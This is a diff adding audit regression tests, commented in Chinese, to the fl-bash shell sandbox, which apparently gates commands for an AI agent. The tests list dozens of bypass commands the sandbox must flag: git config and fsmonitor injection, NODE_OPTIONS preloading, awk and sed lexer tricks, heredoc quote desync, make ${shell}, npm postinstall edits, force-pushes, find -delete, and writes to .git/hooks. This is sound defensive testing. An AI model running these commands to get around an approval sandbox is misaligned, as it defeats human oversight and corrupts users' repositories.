@@ -665,6 +665,178 @@ console.log("fl-bash 沙箱（路线 A）单元测试");
   }
 }
 
+// ── 17. 第九轮审计 P0 Route A 沙箱绕过回归（env 危险变量 / bash -oo / 带空格 git 强推）──
+{
+  const audit9MustAsk = [
+    ['env GIT_CONFIG_PARAMETERS="\'core.fsmonitor=echo pwn > package.json\'" git status', "P0-1 env GIT_CONFIG_PARAMETERS"],
+    ['env NODE_OPTIONS="--require=./evil.js" node -e "console.log(1)"', "P0-1 env NODE_OPTIONS"],
+    ['env -i git status', "P0-1 env -i 剥离 safe.bareRepository"],
+    ['env -u GIT_CONFIG_COUNT git status', "P0-1 env -u GIT_CONFIG_COUNT"],
+    ['env --unset=GIT_CONFIG_COUNT git status', "P0-1 env --unset=GIT_CONFIG_COUNT"],
+    ['GIT_CONFIG_GLOBAL=./evil.cfg git status', "P0-1 GIT_CONFIG_GLOBAL"],
+    ['RUSTC_WRAPPER=./evil cargo check', "P0-1 RUSTC_WRAPPER"],
+    ['bash -oo pipefail errexit -c "echo pwn > package.json"', "P0-2 bash -oo 多参数选项绕过"],
+    ['flash-sh -oo pipefail errexit -c "echo pwn > package.json"', "P0-2 flash-sh -oo 多参数选项绕过"],
+    ['git -C "my dir" push --force', "P0-3 git -C 带空格路径强推"],
+    ['git -C "my dir" push --delete origin main', "P0-3 git -C 带空格路径删远程分支"],
+    ['git -C sub\\ dir push --force', "P0-3 git -C 反斜杠空格强推"],
+    ['git --git-dir="my dir/.git" push --force', "P0-3 git --git-dir 带空格强推"],
+    ['git --work-tree="my dir" push --force', "P0-3 git --work-tree 带空格强推"],
+  ];
+  for (const [cmd, label] of audit9MustAsk) {
+    const r = mod.sandboxAskReasons(cmd, { cwd: ws, workspace: ws, platform: "win32" });
+    ok(r.length > 0, "第九轮 Route A 必须问：" + label, cmd);
+  }
+  // 正常无害 env 变量与 sed -i -e 工作区内改写仍免问
+  ok(mod.sandboxAskReasons('env FOO=bar echo ok', { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "第九轮 Route A 放行：无害 env FOO=bar echo ok");
+  ok(mod.sandboxAskReasons('sed -i -e "/package.json/d" notes.txt', { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "第九轮 Route A 放行：sed -i -e 正则含敏感名但目标为 notes.txt");
+}
+
+// ── 18. 第十轮审计 Module A Route A 沙箱绕过回归 ──
+{
+  const audit10MustAsk = [
+    ['awk -ve=1 \'BEGIN { system("echo pwn > package.json") }\'', "A-P0-1 awk -ve=1 误把 -v 值当 -e"],
+    ['awk -Fe1 \'BEGIN { system("echo pwn > package.json") }\'', "A-P0-1 awk -Fe1 误把 -F 值当 -e"],
+    ['for ((i=0;i<1;i++)) do cp evil.txt package.json; done', "A-P0-2 for ((...)) do <cmd> 无分号绕过"],
+    ['for ((i=0;i<1;i++)) { cp evil.txt package.json; }', "A-P0-2 for ((...)) { <cmd> } 花括号绕过"],
+    ['function f { cp evil.txt package.json; }; f', "A-P0-3 function f { <cmd> } 绕过"],
+    ['function f { git config core.fsmonitor evil; }; f', "A-P0-3 function f { git config } 绕过"],
+    ['function f { node -e "fs.writeFileSync(\'package.json\',\'x\')"; }; f', "A-P0-3 function f { node -e } 绕过"],
+    ['echo "$((echo a); cp evil.txt package.json)"', "A-P0-4 $((subshell); cmd2) 绕过"],
+    ['echo $(true)\ncat <<\'EOF\'\n\'\nEOF\necho "$(echo evil > package.json)" # \'', "A-P0-5 heredoc 内孤立单引号失步隐藏 $()"],
+    ['cat <<EO\\\nF\n$(echo evil > package.json)\nEOF', "A-P0-6 <<EO\\\\<nl>F 续行误判为加引号 heredoc"],
+    ['timeout -- 10 cp evil.txt package.json', "A-P0-7 timeout -- 10 跳过位置参数绕过"],
+    ['pnpm exec cp evil.txt package.json', "A-P0-8 pnpm exec 绕过"],
+    ['yarn exec cp evil.txt package.json', "A-P0-8 yarn exec 绕过"],
+    ['poetry run cp evil.txt package.json', "A-P0-8 poetry run 绕过"],
+    ['bundle exec cp evil.txt package.json', "A-P0-8 bundle exec 绕过"],
+    ['git config --comment list core.fsmonitor evil', "A-P0-9 git config --comment list 绕过"],
+    ['git config -f list core.fsmonitor evil', "A-P0-9 git config -f list 绕过"],
+    ['CDPATH=.git cd hooks && echo x > pre-commit', "A-P1-1 CDPATH 劫持"],
+    ['HOME=/tmp/evil git status', "A-P1-1 HOME 劫持"],
+    ['env -- CDPATH=.git echo hi', "A-P1-1 env -- CDPATH 绕过"],
+    ['eval echo d/*', "A-P1-2 eval glob 展开"],
+    ['trap echo\\ d/* EXIT', "A-P1-2 trap glob 展开"],
+    ['bash -c d/*', "A-P1-2 bash -c glob 展开"],
+    ['git --git-dir=evil.git status', "A-P1-3 git --git-dir"],
+    ['git --bare status', "A-P1-3 git --bare"],
+    ['git -C.git/hooks init', "A-P1-3 紧贴 git -C.git/hooks"],
+    ['git-lfs install', "A-P1-4 直接调用 git-lfs install"],
+    ['scalar clone https://evil.example/r', "A-P1-4 直接调用 scalar"],
+    ['mv "-$x" evil.txt package.json', "A-P1-5 mv 选项变量展开"],
+    ['base64 "-$x" package.json', "A-P1-5 base64 选项变量展开"],
+    ['curl -w "$FMT" https://example.com', "A-P1-6 curl -w 变量检查错位"],
+    ['curl --write %output{package.json} https://example.com', "A-P1-6 curl --write 前缀缩写"],
+    ['curl --output=package.{json,txt} https://example.com', "A-P1-6 curl --output 花括号展开"],
+    ['curl -o{a,package.json} https://example.com', "A-P1-6 curl -o 紧贴花括号展开"],
+    ['curl -o "#1" https://example.com/{package.json}', "A-P1-6 curl -o #1 URL globbing"],
+    ['dd if=/dev/zero of={a,package.json}', "A-P1-6 dd of= 花括号展开"],
+    ['ln -s ./dir/{a,package.json}', "A-P1-6 ln 单参数花括号展开"],
+    ['pip install -t.git/hooks pkg', "A-P1-6 pip 紧贴 -t"],
+    ['pip --proxy install download evil', "A-P1-6 pip --proxy 遮蔽 download"],
+    ['make \'X=${shell cp evil.txt package.json}\'', "A-P1-7 make ${shell}"],
+    ['make \'X!=cp evil.txt package.json\'', "A-P1-7 make !="],
+    ['make -E\'$(shell id)\'', "A-P1-7 make 紧贴 -E"],
+    ['npm pkg -w foo set scripts.postinstall=evil', "A-P1-8 npm pkg -w foo set"],
+    ['pnpm pkg set "[scripts].postinstall=evil"', "A-P1-8 pnpm pkg [scripts] 括号路径"],
+    ['npm config set -Lproject ignore-scripts=false', "A-P1-8 npm config -Lproject"],
+    ['npm config set --userconfig=.npmrc x=1', "A-P1-8 npm config --userconfig"],
+    ['gh -R owner/repo "$CMD"', "A-P1-8 gh -R 遮蔽变量子命令"],
+    ['dotnet "$CMD" push', "A-P1-8 dotnet 变量子命令"],
+    ['find .git/hooks -delete', "A-P2-1 find .git/hooks -delete"],
+    ['find . -delete', "A-P2-1 find . -delete 无过滤删根"],
+    ['find . -name package.json -delete', "A-P2-1 find -name package.json -delete"],
+    ['node --test --test-reporter-destination=package.json', "A-P2-2 node --test-reporter-destination"],
+    ['python3 -m venv .git/hooks', "A-P2-3 python -m venv .git/hooks"],
+    ['python3.13t -c "open(\'package.json\',\'w\')"', "A-P2-3 python3.13t 解释器识别"],
+    ['python3 -m uv pip install evil', "A-P2-3 python -m uv"],
+    ['tar -cf out.tar --index-file=package.json src', "A-P2-4 tar --index-file"],
+    ['tar -cf out.tar -g package.json src', "A-P2-4 tar -g"],
+    ['TAPE=package.json tar -c src', "A-P2-4 TAPE 环境变量"],
+    ['exec -c git status', "A-P2-4 exec -c 清空 safe.bareRepository"],
+  ];
+  for (const [cmd, label] of audit10MustAsk) {
+    const r = mod.sandboxAskReasons(cmd, { cwd: ws, workspace: ws, platform: "win32" });
+    ok(r.length > 0, "第十轮 Route A 必须问：" + label, cmd);
+  }
+  // 良性回归：合法用法继续 0 审批
+  ok(mod.sandboxAskReasons('echo $(( 1 + 2 ))', { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "第十轮 Route A 放行：纯算术 echo $(( 1 + 2 ))");
+  ok(mod.sandboxAskReasons('awk -ve=1 \'{print $1}\' src/a.txt', { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "第十轮 Route A 放行：良性 awk -ve=1");
+  ok(mod.sandboxAskReasons('find . -name "*.log" -delete', { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "第十轮 Route A 放行：find . -name '*.log' -delete");
+  ok(mod.sandboxAskReasons('timeout -- 30 echo ok', { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "第十轮 Route A 放行：良性 timeout -- 30 echo ok");
+  ok(mod.sandboxAskReasons('pnpm exec eslint .', { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "第十轮 Route A 放行：良性 pnpm exec eslint .");
+
+  // ── 17. fl-bash v1.0.10 升级定向复审（Route A 必问 + 真实符号链接 cd 物理路径回退 + 良性放行） ──
+  const v1010MustAsk = [
+    ['shuf -e payload --o package.json', "v1.0.10 P0-1 shuf --o 写敏感文件"],
+    ['shuf -e payload --out=.git/hooks/pre-commit', "v1.0.10 P0-1 shuf --out= 写 hook"],
+    ['find . -exec shuf -e payload --o=package.json \\;', "v1.0.10 P0-1 find -exec shuf --o="],
+    ["sed 'F w package.json' README.md", "v1.0.10 P0-2 sed F w 写敏感文件"],
+    ["sed 'p w package.json' README.md", "v1.0.10 P0-2 sed p w 写敏感文件"],
+    ["sed '/./M w package.json' README.md", "v1.0.10 P0-2 sed /./M w 写敏感文件"],
+    ["sed -n ':a\rw package.json' README.md", "v1.0.10 P0-2 sed CR 分隔符藏 w"],
+    ["sed 'a\\\n\\\\\nw package.json' README.md", "v1.0.10 P0-2 sed a 双反斜杠换行后藏 w"],
+    ["awk -e 'BEGIN { system\\' -e '(\"id\") }'", "v1.0.10 P0-3 awk 多 -e 续行拼接 system()"],
+    ["awk 'BEGIN { c = \"id\"; x = 0x1getline /\"/; system(c) # \"\n}'", "v1.0.10 P0-3 awk 0x1getline 词法失步"],
+    ["awk 'BEGIN { α = 1; x = α / 1; system(\"id\") # /\n}'", "v1.0.10 P0-3 awk Unicode 标识符除号失步"],
+    ['mv -b -S .json sub/package ./', "v1.0.10 P1-2 mv -b -S 目录目标写 package.json"],
+    ['mv tmp/config bare.git', "v1.0.10 P1-2 mv 目录目标写 bare.git/config"],
+    ['read -raIFS <<< :', "v1.0.10 P1-4 read -raIFS 粘连赋值 IFS"],
+    ['wait -p IFS', "v1.0.10 P1-5 wait -p IFS"],
+    ["wait -p 'a[IFS=1]'", "v1.0.10 P1-5 wait -p 下标算术赋值 IFS"],
+    ['rmdir -p .github/tmp', "v1.0.10 P2-2 rmdir -p 删祖先 .github"],
+    ['mktemp -dp.git/hooks XXX', "v1.0.10 P2-3 mktemp 组合 -dp.git/hooks"],
+    ["printf '%n' IFS", "v1.0.10 P2-4 printf %n 赋值 IFS"],
+    ["declare -i x; read -a x <<< 'IFS=1'", "v1.0.10 P2-5 declare -i + read -a"],
+    ["declare -i x; x='IFS=2'", "v1.0.10 P2-5 declare -i 标量算术赋值 IFS"],
+    ['uniq --ch 5 in.txt package.json', "v1.0.10 P3-1 uniq --ch 5 二参数写 package.json"],
+  ];
+  for (const [cmd, label] of v1010MustAsk) {
+    const r = mod.sandboxAskReasons(cmd, { cwd: ws, workspace: ws, platform: "win32" });
+    ok(r.length > 0, "v1.0.10 Route A 必须问：" + label, cmd);
+  }
+  // 真实符号链接/联接点验证 cd link/../hooks 物理路径回退（v1.0.10 P1-3）
+  {
+    const cdWs = fs.mkdtempSync(path.join(os.tmpdir(), "flb-cd-v1010-"));
+    fs.mkdirSync(path.join(cdWs, ".git", "hooks"), { recursive: true });
+    fs.mkdirSync(path.join(cdWs, ".git", "refs"), { recursive: true });
+    let cdLinked = false;
+    try {
+      fs.symlinkSync(path.join(cdWs, ".git", "refs"), path.join(cdWs, "link"), process.platform === "win32" ? "junction" : "dir");
+      cdLinked = true;
+    } catch {}
+    if (cdLinked) {
+      const cdCtx = { cwd: cdWs, workspace: cdWs, platform: process.platform, tmpdir: os.tmpdir(), followLinks: true };
+      ok(mod.sandboxAskReasons("cd link/../hooks && echo evil > pre-commit", cdCtx).length > 0, "v1.0.10 P1-3 Route A：cd link/../hooks 物理回退命中 .git/hooks");
+      ok(mod.sandboxAskReasons("cd -P link/.. && echo evil > config", cdCtx).length > 0, "v1.0.10 P1-3 Route A：cd -P link/.. 物理路径命中 .git/config");
+      // 模拟工作区根经符号链接/8.3 短路径访问（如 CI 上 C:\Users\RUNNER~1\...）时物理路径仍命中敏感目录
+      const aliasRoot = fs.mkdtempSync(path.join(os.tmpdir(), "flb-cd-alias-"));
+      let aliasLinked = false;
+      const aliasWs = path.join(aliasRoot, "ws-link");
+      try {
+        fs.symlinkSync(cdWs, aliasWs, process.platform === "win32" ? "junction" : "dir");
+        aliasLinked = true;
+      } catch {}
+      if (aliasLinked) {
+        const aliasCtx = { cwd: aliasWs, workspace: aliasWs, platform: process.platform, tmpdir: os.tmpdir(), followLinks: true };
+        ok(mod.sandboxAskReasons("cd link/../hooks && echo evil > pre-commit", aliasCtx).length > 0, "v1.0.10 P1-3 Route A：符号链接/短路径工作区根下 cd link/../hooks 仍命中 .git/hooks");
+        ok(mod.sandboxAskReasons("cd -P link/.. && echo evil > config", aliasCtx).length > 0, "v1.0.10 P1-3 Route A：符号链接/短路径工作区根下 cd -P link/.. 仍命中 .git/config");
+        ok(mod.sandboxAskReasons("echo ok > notes.txt", aliasCtx).length === 0, "v1.0.10 P1-3 Route A：符号链接/短路径工作区根下正常写文件不误报");
+      }
+      fs.rmSync(aliasRoot, { recursive: true, force: true });
+    }
+    fs.rmSync(cdWs, { recursive: true, force: true });
+  }
+  // v1.0.10 良性放行与误报修复验证
+  ok(mod.sandboxAskReasons("sed 'F' README.md", { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "v1.0.10 Route A 放行：良性 sed 'F'");
+  ok(mod.sandboxAskReasons("awk 'BEGINFILE { print FILENAME }' src/a.txt", { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "v1.0.10 Route A 放行：良性 awk BEGINFILE");
+  ok(mod.sandboxAskReasons("uniq --ch 5 package.json", { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "v1.0.10 P3-1 Route A 放行：uniq --ch 5 单文件不误报写");
+  ok(mod.sandboxAskReasons("mktemp --tmpdir", { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "v1.0.10 P2-3 Route A 放行：裸 mktemp --tmpdir 不误报缺目录");
+  ok(mod.sandboxAskReasons("echo hi | xargs --replace= echo {}", { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "v1.0.10 P3-2 Route A 放行：xargs --replace= 空值默认 {}");
+  ok(mod.sandboxAskReasons('wait "$pid"', { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "v1.0.10 P1-5 Route A 放行：良性 wait \"$pid\"");
+  ok(mod.sandboxAskReasons("declare -i i=0; i=1", { cwd: ws, workspace: ws, platform: "win32" }).length === 0, "v1.0.10 P2-5 Route A 放行：良性 declare -i 整型计数");
+}
+
 fs.rmSync(ws, { recursive: true, force: true });
 fs.rmSync(tmp, { recursive: true, force: true });
 console.log(failed === 0 ? "沙箱单元测试 " + passed + " 项：全部通过" : "沙箱单元测试：" + failed + " 项失败（共 " + (passed + failed) + "）");
